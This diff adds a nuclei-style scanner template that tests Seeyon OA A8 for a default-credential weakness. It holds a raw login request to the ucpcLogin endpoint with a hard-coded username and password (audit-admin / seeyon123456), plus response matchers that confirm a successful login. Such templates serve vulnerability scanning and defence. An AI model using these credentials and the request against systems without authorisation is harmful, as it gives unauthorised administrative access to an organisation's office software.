@@ -1,0 +1,45 @@
+id: seeyon-a8-default-login
+name: Seeyon OA A8 - Default Login
+author: SleepingBag945
+severity: high
+description: Seeyon (seeyon) OA A8+ Enterprise Edition has a weak password vulnerability, which can be used to log in to the background
+tags:
+- seeyon
+- oa
+- default-login
+- vuln
+- nuclei
+info:
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /seeyon/rest/authentication/ucpcLogin HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    UserAgentFrom=iphone&login_username={{username}}&login_password={{password}}'
+  attack: pitchfork
+  payloads:
+    username:
+    - audit-admin
+    password:
+    - seeyon123456
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - '"LoginOK":"ok"'
+    - audit-admin
+  - type: word
+    part: header
+    words:
+    - application/json
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
